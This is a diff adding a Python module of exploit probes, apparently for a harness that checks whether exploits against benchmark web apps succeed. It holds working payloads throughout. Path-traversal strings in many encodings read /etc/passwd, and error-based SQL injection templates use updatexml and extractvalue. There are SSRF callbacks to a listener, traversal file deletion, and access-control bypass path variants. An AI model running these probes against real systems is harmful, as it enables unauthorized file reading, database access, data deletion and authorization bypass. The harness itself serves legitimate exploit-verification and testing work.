@@ -1,0 +1,260 @@
+#!/usr/bin/env python3
+"""Attacker-establishable, differential probes -- one factory per vuln class.
+
+Each factory takes the app STRUCTURE (endpoint/params/creds, from Agent 1's map)
+and returns a `Probe`: a callable `probe(is_exploit: bool) -> Signal`. The harness
+(verifier.differential) calls it twice -- once with the real payload, once with a
+benign control -- and decides the verdict. None of these probes consult the target's
+self-reported success; every one returns an effect-based Signal.
+"""
+from __future__ import annotations
+
+import os
+import re
+import subprocess
+import time
+import urllib.parse
+import uuid
+
+from . import verifier as V
+from .listener import OOBListener
+
+
+def _curl(args: list[str], timeout: int = 12, jar: str | None = None) -> str:
+    cookie = ["-b", jar, "-c", jar] if jar else []
+    try:
+        return subprocess.run(["curl", "-s", *cookie, *args], capture_output=True,
+                              text=True, timeout=timeout).stdout
+    except Exception:
+        return ""
+
+
+def curl_login(base: str, login_page: str, login_action: str, user: str, pw: str, *,
+               user_field: str = "username", pass_field: str = "password",
+               jar: str | None = None) -> str:
+    """Generic token-aware form login -> returns the cookie-jar path. Structure
+    (pages, field names, creds) are inputs from the map; the flow is generic."""
+    jar = jar or f"/tmp/xt_jar_{uuid.uuid4().hex[:8]}"
+    tok = None
+    if login_page:
+        pg = _curl(["--max-time", "12", base + login_page], jar=jar)
+        m = re.search(r'name=["\']([^"\']*token[^"\']*)["\'][^>]*value=["\']([^"\']*)["\']', pg, re.I)
+        if m:
+            tok = (m.group(1), m.group(2))
+    data = [f"--data-urlencode", f"{user_field}={user}",
+            "--data-urlencode", f"{pass_field}={pw}", "--data-urlencode", "vercode="]
+    if tok:
+        data += ["--data-urlencode", f"{tok[0]}={tok[1]}"]
+    _curl(["--max-time", "12", "-X", "POST", *data, base + login_action], jar=jar)
+    return jar
+
+
+# --- path-traversal : CONTENT_CANARY (root:x:0:0) --------------------------------
+_DOTDOT = ["../", "..%2f", "..%2F", "..%252f", "..%255c", "..%5c", "..\\",
+           "%2e%2e/", "%2e%2e%2f", "%2e%2e%5c", "%252e%252e%252f",
+           "....//", "..%c0%af", "..%c1%9c", "..%00/", "..;/"]
+
+def _enc(dd: str, path: str) -> str:
+    if "%252f" in dd: return path.replace("/", "%252f")
+    if "%2f" in dd.lower() or "%c0%af" in dd or "%c1%9c" in dd: return path.replace("/", "%2f")
+    if "%5c" in dd.lower() or "\\" in dd: return path.replace("/", "%5c")
+    return path
+
+def traversal_probe(prefix: str) -> V.Probe:
+    """prefix = file-serving endpoint, e.g. http://host:port/api/file/ ."""
+    if not prefix.endswith("/"):
+        prefix += "/"
+    payloads = set()
+    for dd in _DOTDOT:
+        for depth in range(1, 11):
+            payloads.add(dd * depth + _enc(dd, "etc/passwd"))
+            payloads.add(dd * depth + "etc/passwd")
+    payloads = sorted(payloads)
+
+    def probe(is_exploit: bool) -> V.Signal:
+        if is_exploit:
+            for p in payloads:
+                out = _curl(["--path-as-is", "--max-time", "6", prefix + p], timeout=10)
+                if "root:x:0:0" in out:
+                    return V.content_canary(True, f"GET {prefix}{p} -> {out.splitlines()[0][:80]}")
+            return V.content_canary(False)
+        # control: a benign, non-traversal filename on the same endpoint
+        out = _curl(["--path-as-is", "--max-time", "6", prefix + "robots.txt"], timeout=10)
+        return V.content_canary("root:x:0:0" in out, "control benign filename")
+
+    return probe
+
+
+def query_traversal_probe(base: str, endpoint: str, traversal_param: str,
+                          companions: dict, *, jar: str | None = None) -> V.Probe:
+    """File-read where the traversal rides a QUERY PARAM (e.g. comfyui /view
+    ?filename=passwd&type=input&subfolder=<traversal>), not the path suffix.
+    Same CONTENT_CANARY oracle (root:x:0:0); companions are fixed map-supplied params."""
+    seqs = []
+    for dd in ("%252e%252e%252f", "..%2f", "../", "%2e%2e%2f", "..%252f"):
+        for depth in range(1, 9):
+            seqs.append(dd * depth + ("etc" if dd.endswith("f") else "etc/"))
+    def fire(trav: str) -> str:
+        params = dict(companions); params[traversal_param] = trav
+        return _curl(["--path-as-is", "--max-time", "8",
+                      base + endpoint + "?" + "&".join(f"{k}={v}" for k, v in params.items())],
+                     timeout=12, jar=jar)
+    def probe(is_exploit: bool) -> V.Signal:
+        if is_exploit:
+            for s in seqs:
+                out = fire(s)
+                if "root:x:0:0" in out:
+                    return V.content_canary(True, f"{endpoint}?{traversal_param}={s} -> {out.splitlines()[0][:70]}")
+            return V.content_canary(False)
+        out = fire("benign_subfolder")  # control: no traversal
+        return V.content_canary("root:x:0:0" in out, "control benign param")
+    return probe
+
+
+# --- sqli : DB_READBACK (attacker-chosen nonce echoed by the DB engine) -----------
+def sqli_probe(url: str, param: str | None = None) -> V.Probe:
+    sp = urllib.parse.urlsplit(url)
+    params = urllib.parse.parse_qs(sp.query)
+    param = param or (list(params)[0] if params else "id")
+    base = f"{sp.scheme}://{sp.netloc}{sp.path}"
+
+    def fire(value: str) -> str:
+        q = urllib.parse.urlencode({param: value})
+        return _curl(["--max-time", "15", f"{base}?{q}"], timeout=20)
+
+    def probe(is_exploit: bool) -> V.Signal:
+        if is_exploit:
+            nonce = uuid.uuid4().hex[:8].upper()   # attacker-chosen; no benchmark table needed
+            expr = f"concat(0x7e,0x{nonce.encode().hex()},0x7e)"
+            for tmpl in (f'1" AND updatexml(1,{expr},1) AND "1"="1',
+                         f"1' AND updatexml(1,{expr},1) AND '1'='1",
+                         f"1) AND extractvalue(1,{expr}) AND (1=1",
+                         f"1 AND extractvalue(1,{expr})"):
+                body = fire(tmpl)
+                if f"~{nonce}~" in body or re.search(rf"~{nonce}~", body):
+                    return V.db_readback(True, f"DB echoed attacker nonce ~{nonce}~ via error-based injection")
+            return V.db_readback(False)
+        # control: benign value, no SQL metacharacters -> DB must not echo any nonce
+        body = fire("1")
+        leaked = bool(re.search(r"~[0-9A-F]{8}~", body))
+        return V.db_readback(leaked, "control benign value")
+
+    return probe
+
+
+# --- ssrf : OOB_LISTENER (attacker's own callback) -------------------------------
+def ssrf_probe(base: str, endpoint: str, url_param: str, *, extra: dict | None = None,
+               method: str = "GET", listener: OOBListener, jar: str | None = None) -> V.Probe:
+    extra = extra or {}
+
+    def fire(value: str) -> None:
+        params = dict(extra); params[url_param] = value
+        q = urllib.parse.urlencode(params)
+        if method.upper() == "GET":
+            _curl(["--max-time", "15", base + endpoint + ("&" if "?" in endpoint else "?") + q], timeout=20, jar=jar)
+        else:
+            _curl(["--max-time", "15", "-X", "POST", "-d", q, base + endpoint], timeout=20, jar=jar)
+
+    def probe(is_exploit: bool) -> V.Signal:
+        token = listener.new_token()
+        if is_exploit:
+            fire(listener.url(token))
+            time.sleep(2.0)
+            if listener.received(token):
+                return V.oob_listener(True, f"listener received callback carrying {token}")
+            return V.oob_listener(False)
+        # control: a benign non-URL value -> the server has nothing to fetch
+        fire("not-a-url-" + token)
+        time.sleep(1.5)
+        return V.oob_listener(listener.received(token), "control benign non-URL value")
+
+    return probe
+
+
+# --- file-deletion : PLANTED_STATE (attacker plants its own canary) --------------
+_FOLDERS = ["../../../../../../../../tmp/", "../../../../../../tmp/",
+            "..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2ftmp/",
+            "....//....//....//....//....//....//....//tmp/"]
+
+def filedel_probe(base: str, del_endpoint: str, folder_param: str, file_param: str, *,
+                  container: str, jar: str | None = None, prep: list[str] | None = None,
+                  plant_user: str = "www-data", plant_dir: str = "/tmp") -> V.Probe:
+    """Plants a UNIQUELY-NAMED canary in the target container (attacker's own, not the
+    benchmark's), fires the deletion, and confirms via the file's actual present->absent
+    transition. The canary is planted AS THE WEB USER so the vulnerable process can
+    legitimately unlink it (a sticky /tmp blocks cross-user deletes -- that would hide a
+    real vuln). Verified via docker (harness-assisted)."""
+    prep = prep or []
+
+    def plant() -> str:
+        name = f"canary_{uuid.uuid4().hex[:10]}.txt"
+        subprocess.run(["docker", "exec", "-u", plant_user, container, "sh", "-c",
+                        f"echo attacker-canary > {plant_dir}/{name}"], capture_output=True, timeout=15)
+        return name
+
+    def exists(name: str) -> bool:
+        r = subprocess.run(["docker", "exec", container, "sh", "-c",
+                            f"test -f {plant_dir}/{name} && echo YES || echo NO"],
+                           capture_output=True, text=True, timeout=15)
+        return "YES" in r.stdout
+
+    def post(folder: str, fname: str) -> None:
+        for p in prep:
+            _curl(["--max-time", "10", base + p], timeout=12, jar=jar)
+        data = urllib.parse.urlencode({folder_param: folder, file_param: fname})
+        _curl(["--max-time", "12", "-X", "POST", "-d", data, base + del_endpoint], timeout=15, jar=jar)
+
+    def probe(is_exploit: bool) -> V.Signal:
+        name = plant()
+        if not exists(name):
+            return V.planted_state(False, attacker_side=False, evidence="canary plant failed")
+        if is_exploit:
+            for folder in _FOLDERS:
+                post(folder, name)
+                if not exists(name):
+                    return V.planted_state(True, attacker_side=False,
+                                           evidence=f"/tmp/{name} present->absent after traversal delete ({folder})")
+            return V.planted_state(False, attacker_side=False, evidence=f"/tmp/{name} survived all payloads")
+        # control: benign params (no traversal, nonexistent target) -> our canary must survive
+        post("uploads/", "does_not_exist_" + name)
+        return V.planted_state(not exists(name), attacker_side=False, evidence="control benign delete")
+
+    return probe
+
+
+# --- access-control : BASELINE_DIFF (vs the established unauth baseline) ----------
+def aclbypass_probe(base: str, path: str) -> V.Probe:
+    seg = path.strip("/").split("/")
+
+    def variants() -> list[str]:
+        v = []
+        for i in range(1, len(seg)):
+            head, tail = "/".join(seg[:i]), "/".join(seg[i:])
+            for tok in [";/", "/;/", "/.;/", "//", "/./", "/%2e/", ";foo/", "..;/", "/%2e%2e/"]:
+                v.append(f"/{head}{tok}{tail}")
+        v += [path + s for s in [";", "%20", "..;/", ".json", "/."]]
+        return list(dict.fromkeys(v))
+
+    def looks_privileged(body: str) -> bool:
+        return (len(body) > 30 and ('"' in body or '[' in body)
+                and not re.search(r"nauthor|denied|forbidden|login|401|403", body, re.I))
+
+    # establish the baseline: the protected path WITHOUT bypass must be denied
+    base_body = _curl(["--path-as-is", "--max-time", "6", base + path], timeout=10)
+    base_priv = looks_privileged(base_body)
+
+    def probe(is_exploit: bool) -> V.Signal:
+        if base_priv:   # endpoint isn't actually protected -> no baseline to differ from
+            return V.Signal(V.SignalKind.BASELINE_DIFF, False, True, "endpoint not protected; no baseline")
+        if is_exploit:
+            for p in variants():
+                body = _curl(["--path-as-is", "--max-time", "6", base + p], timeout=10)
+                if looks_privileged(body):
+                    return V.Signal(V.SignalKind.BASELINE_DIFF, True, True,
+                                    f"GET {p} returned privileged data absent from the unauth baseline")
+            return V.Signal(V.SignalKind.BASELINE_DIFF, False, True)
+        # control: the plain protected path again -> must stay denied
+        body = _curl(["--path-as-is", "--max-time", "6", base + path], timeout=10)
+        return V.Signal(V.SignalKind.BASELINE_DIFF, looks_privileged(body), True, "control plain protected path")
+
+    return probe
